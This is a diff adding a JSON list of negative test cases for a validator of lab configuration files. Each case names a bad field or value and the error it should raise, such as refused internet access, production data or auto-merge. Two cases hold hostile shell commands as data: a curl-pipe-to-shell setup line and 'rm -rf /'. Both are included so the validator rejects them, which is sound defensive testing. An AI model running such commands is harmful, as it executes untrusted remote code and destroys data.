@@ -1,0 +1,357 @@
+[
+ {
+  "name": "unknown top-level field",
+  "patch": {
+   "colour": "blue"
+  },
+  "error": "unknown field 'colour'"
+ },
+ {
+  "name": "missing mandatory field",
+  "drop": [
+   "network"
+  ],
+  "error": "missing network"
+ },
+ {
+  "name": "unknown case field",
+  "patch": {
+   "cases.0.weight": 3
+  },
+  "error": "unknown field 'weight'"
+ },
+ {
+  "name": "missing case field",
+  "drop": [
+   "cases.1.required"
+  ],
+  "error": "missing required"
+ },
+ {
+  "name": "missing limit",
+  "drop": [
+   "limits.total_usd"
+  ],
+  "error": "missing total_usd"
+ },
+ {
+  "name": "unknown limit",
+  "patch": {
+   "limits.gpus": 4
+  },
+  "error": "unknown field 'gpus'"
+ },
+ {
+  "name": "setup script",
+  "patch": {
+   "setup": "curl https://example.invalid/x.sh | sh"
+  },
+  "error": "would be something to run"
+ },
+ {
+  "name": "case command",
+  "patch": {
+   "cases.0.command": "rm -rf /"
+  },
+  "error": "would be something to run"
+ },
+ {
+  "name": "driver not in catalog",
+  "patch": {
+   "cases.0.driver": "owner-script.v9"
+  },
+  "error": "not an approved executable"
+ },
+ {
+  "name": "driver not approved for scenario",
+  "patch": {
+   "cases.2.driver": "cart-client.v1"
+  },
+  "error": "not an approved executable"
+ },
+ {
+  "name": "second fenced block",
+  "text_append": "\n```sh\nmake lab\n```\n",
+  "error": "exactly one fenced block"
+ },
+ {
+  "name": "fence not json",
+  "text_replace": [
+   "~~~json",
+   "~~~sh"
+  ],
+  "error": "must be json"
+ },
+ {
+  "name": "unclosed fence",
+  "text_replace": [
+   "\n~~~\n\nProse",
+   "\n\nProse"
+  ],
+  "error": "not closed"
+ },
+ {
+  "name": "duplicate case id",
+  "patch": {
+   "cases.1.id": "lost-ack"
+  },
+  "error": "Duplicate case id"
+ },
+ {
+  "name": "duplicate JSON key",
+  "text_replace": [
+   "\"goal\": \"cart-retry\",",
+   "\"goal\": \"cart-retry\", \"goal\": \"other\","
+  ],
+  "error": "Duplicate key 'goal'"
+ },
+ {
+  "name": "unknown template",
+  "patch": {
+   "template": "prod-mirror"
+  },
+  "error": "template 'prod-mirror' is not in the approved catalog"
+ },
+ {
+  "name": "unknown scenario",
+  "patch": {
+   "cases.0.scenario": "cart.unknown.v1"
+  },
+  "error": "is not in the approved catalog"
+ },
+ {
+  "name": "grader not approved for scenario",
+  "patch": {
+   "cases.0.grader": "cart-empty.v1"
+  },
+  "error": "is not approved for scenario"
+ },
+ {
+  "name": "unknown provider",
+  "patch": {
+   "provider": "my-laptop"
+  },
+  "error": "provider 'my-laptop' is not in the approved catalog"
+ },
+ {
+  "name": "unknown designer",
+  "patch": {
+   "designer": "anyone"
+  },
+  "error": "designer 'anyone' is not in the approved catalog"
+ },
+ {
+  "name": "unknown holdout",
+  "patch": {
+   "holdout_suite": "answers.v1"
+  },
+  "error": "is not in the approved catalog"
+ },
+ {
+  "name": "unknown evidence kind",
+  "patch": {
+   "evidence": [
+    "state-diff",
+    "cleanup-receipt",
+    "video"
+   ]
+  },
+  "error": "evidence kind 'video'"
+ },
+ {
+  "name": "seed outside synthetic seeds",
+  "patch": {
+   "cases.0.seed": 5000
+  },
+  "error": "outside the approved synthetic seeds"
+ },
+ {
+  "name": "predicate not offered",
+  "patch": {
+   "cases.0.predicates": [
+    "one_item",
+    "looks_fine"
+   ]
+  },
+  "error": "predicate 'looks_fine'"
+ },
+ {
+  "name": "threshold out of range",
+  "patch": {
+   "cases.0.thresholds": {
+    "max_mutations": 9
+   }
+  },
+  "error": "threshold max_mutations"
+ },
+ {
+  "name": "unknown threshold",
+  "patch": {
+   "cases.0.thresholds": {
+    "vibes": 1
+   }
+  },
+  "error": "has no threshold 'vibes'"
+ },
+ {
+  "name": "budget over the catalog cap",
+  "patch": {
+   "limits.total_usd": 5000
+  },
+  "error": "limits.total_usd"
+ },
+ {
+  "name": "zero budget",
+  "patch": {
+   "limits.total_usd": 0
+  },
+  "error": "limits.total_usd"
+ },
+ {
+  "name": "negative budget",
+  "patch": {
+   "limits.total_usd": -5
+  },
+  "error": "limits.total_usd"
+ },
+ {
+  "name": "budget as text",
+  "patch": {
+   "limits.total_usd": "20"
+  },
+  "error": "limits.total_usd"
+ },
+ {
+  "name": "NaN budget",
+  "text_replace": [
+   "\"total_usd\":20",
+   "\"total_usd\":NaN"
+  ],
+  "error": "not a number LAB.md accepts"
+ },
+ {
+  "name": "too many labs",
+  "patch": {
+   "limits.concurrent_labs": 40
+  },
+  "error": "limits.concurrent_labs"
+ },
+ {
+  "name": "allocation too long",
+  "patch": {
+   "limits.allocation_minutes": 600
+  },
+  "error": "limits.allocation_minutes"
+ },
+ {
+  "name": "retention too long",
+  "patch": {
+   "limits.retention_days": 365
+  },
+  "error": "limits.retention_days"
+ },
+ {
+  "name": "one clean round",
+  "patch": {
+   "clean_rounds": 1
+  },
+  "error": "clean_rounds"
+ },
+ {
+  "name": "bad deadline",
+  "patch": {
+   "deadline": "next friday"
+  },
+  "error": "deadline is a UTC time"
+ },
+ {
+  "name": "past deadline",
+  "patch": {
+   "deadline": "2020-01-01T00:00:00Z"
+  },
+  "error": "has passed"
+ },
+ {
+  "name": "open network",
+  "patch": {
+   "network": "internet"
+  },
+  "error": "network 'internet' is refused"
+ },
+ {
+  "name": "listed hosts",
+  "patch": {
+   "network": [
+    "api.example.com"
+   ]
+  },
+  "error": "is refused"
+ },
+ {
+  "name": "real data",
+  "patch": {
+   "data": "production-copy"
+  },
+  "error": "synthetic data only"
+ },
+ {
+  "name": "auto merge",
+  "patch": {
+   "delivery": "merge"
+  },
+  "error": "merging stays with the owner"
+ },
+ {
+  "name": "required and disabled",
+  "patch": {
+   "cases.0.enabled": false
+  },
+  "error": "required and disabled"
+ },
+ {
+  "name": "no required case",
+  "patch": {
+   "cases.0.required": false,
+   "cases.1.required": false
+  },
+  "error": "At least one case is required"
+ },
+ {
+  "name": "no cleanup receipt",
+  "patch": {
+   "evidence": [
+    "state-diff",
+    "trace"
+   ]
+  },
+  "error": "cleanup-receipt"
+ },
+ {
+  "name": "newer format",
+  "patch": {
+   "version": 2
+  },
+  "error": "reads up to version 1"
+ },
+ {
+  "name": "version as text",
+  "patch": {
+   "version": "1"
+  },
+  "error": "version is a whole number"
+ },
+ {
+  "name": "float seed",
+  "patch": {
+   "cases.0.seed": 17.0
+  },
+  "error": "seed"
+ },
+ {
+  "name": "bool as seed",
+  "patch": {
+   "cases.0.seed": true
+  },
+  "error": "seed"
+ }
+]
